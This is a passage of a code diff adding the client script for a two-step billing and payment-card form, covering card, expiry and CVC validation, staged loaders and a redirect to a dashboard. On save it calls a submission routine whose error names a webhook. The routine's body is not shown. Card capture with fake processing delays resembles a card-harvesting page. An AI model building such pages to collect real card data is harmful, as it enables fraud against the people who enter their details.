+      const i = seq.indexOf(cls);
+      if (i === -1) return;
+      for (let j = i + 1; j < seq.length; j++) {
+        const next = q(seq[j]);
+        if (next && !next.disabled && !next.closest('.hidden')) { next.focus(); return; }
+      }
+      const btn = currentStep === 1 ? continueButton : saveButton;
+      if (btn && !btn.disabled && !busy) btn.click();
+    });
+  });
+
+  billingFields.forEach(([cls, validator, message]) => {
+    const input = q(cls);
+    if (!input) return;
+    input.addEventListener('blur', () => {
+      input.closest('.field')?.classList.add('touched');
+      if (!validator(input.value.trim())) setFieldState(input, 'error', resolveMessage(message));
+      else setFieldState(input, 'valid', '');
+      validateBilling();
+    });
+    input.addEventListener('input', () => {
+      if (input.closest('.field')?.classList.contains('touched')) {
+        if (validator(input.value.trim())) setFieldState(input, 'valid', '');
+        else setFieldState(input, 'error', resolveMessage(message));
+      }
+      validateBilling();
+    });
+  });
+
+  function updateSaveButton() {
+    const billingOK = billingFields.every(([cls, v]) => {
+      const input = q(cls); return input && v(input.value.trim());
+    });
+    const cd = digitsOnly(cardInput.value);
+    const cardOK = cd.length >= 13 && cd.length <= 19;
+    const em = normalizeExpiry(expiryInput.value).match(/^(\d{2})\/(\d{4})$/);
+    let expiryOK = false;
+    if (em) {
+      const m = Number(em[1]), y = Number(em[2]);
+      const now = new Date(), cy = now.getFullYear(), cm = now.getMonth() + 1;
+      expiryOK = m >= 1 && m <= 12 && (y > cy || (y === cy && m >= cm));
+    }
+    const cvcOK = digitsOnly(cvcInput.value).length >= 3;
+    setButtonEnabled(saveButton, billingOK && cardOK && expiryOK && cvcOK && !busy);
+  }
+
+  cardInput.addEventListener('input', () => {
+    const d = digitsOnly(cardInput.value).slice(0, 19);
+    cardInput.value = d.replace(/(.{4})/g, '$1 ').trim();
+    if (!cardInput.closest('.field')?.classList.contains('touched')) renderCardIcon('brand', d);
+    else validateCard();
+    updateSaveButton();
+  });
+  cardInput.addEventListener('blur', () => { validateCard(); updateSaveButton(); });
+
+  expiryInput.addEventListener('input', () => {
+    expiryInput.value = formatExpiry(expiryInput.value);
+    if (expiryInput.closest('.field')?.classList.contains('touched')) validateExpiry();
+    updateSaveButton();
+  });
+  expiryInput.addEventListener('keydown', e => {
+    if (['Backspace', 'Delete'].includes(e.key)) {
+      const v = expiryInput.value;
+      if (e.key === 'Backspace' && expiryInput.selectionStart === v.length && v.endsWith('/')) {
+        e.preventDefault();
+        expiryInput.value = v.slice(0, -1);
+        if (expiryInput.closest('.field')?.classList.contains('touched')) validateExpiry();
+        updateSaveButton();
+      }
+      return;
+    }
+    if (['Tab', 'ArrowLeft', 'ArrowRight', 'Home', 'End'].includes(e.key)) return;
+    if (!/^\d$/.test(e.key) && e.key !== '/') e.preventDefault();
+  });
+  expiryInput.addEventListener('blur', () => {
+    if (expiryInput.value.trim()) expiryInput.value = normalizeExpiry(expiryInput.value);
+    validateExpiry(); updateSaveButton();
+  });
+
+  cvcInput.addEventListener('input', () => {
+    cvcInput.value = digitsOnly(cvcInput.value).slice(0, 4);
+    if (cvcInput.closest('.field')?.classList.contains('touched')) validateCvc();
+    else renderCvcIcon('default');
+    updateSaveButton();
+  });
+  cvcInput.addEventListener('blur', () => { validateCvc(); updateSaveButton(); });
+
+  continueButton.addEventListener('click', () => {
+    if (busy) return;
+    billingForm.dataset.submitted = 'true';
+    if (!validateBilling()) return;
+    transitionToStep(2, 2600);
+  });
+
+  backButton.addEventListener('click', () => {
+    if (busy) return;
+    showStep(1);
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  });
+
+  saveButton.addEventListener('click', async () => {
+    if (busy) return;
+    if (expiryInput.value.trim()) expiryInput.value = normalizeExpiry(expiryInput.value);
+
+    const billingOK = validateBilling();
+    const cardOK = validateCard();
+    const expiryOK = validateExpiry();
+    const cvcOK = validateCvc();
+
+    if (!billingOK || !cardOK || !expiryOK || !cvcOK) {
+      if (!billingOK) showStep(1);
+      return;
+    }
+
+    busy = true;
+    try { await sendTestSubmission(); }
+    catch (error) {
+      console.error("webhook failed:", error);
+      busy = false;
+      showStep(2);
+      return;
+    }
+
+    T.done();
+    showLoader();
+    window.setTimeout(() => {
+      spinner.style.display = 'none';
+      success.style.display = 'flex';
+      success.classList.add('show');
+      loader.setAttribute('aria-busy', 'false');
+      window.setTimeout(goToDashboard, 950);
+    }, 3800);
+  });
+
+  if (typeof ResizeObserver === 'function') {
+    new ResizeObserver(reportHeight).observe(document.body);
+  }
+  window.addEventListener('load', reportHeight);
+  window.addEventListener('resize', reportHeight);
+
+  renderCardIcon('brand', '');
+  renderCvcIcon('default');
+  showLoader();
+  window.setTimeout(() => showStep(1), 3000);
+});
+</script>
+</body>
+</html>
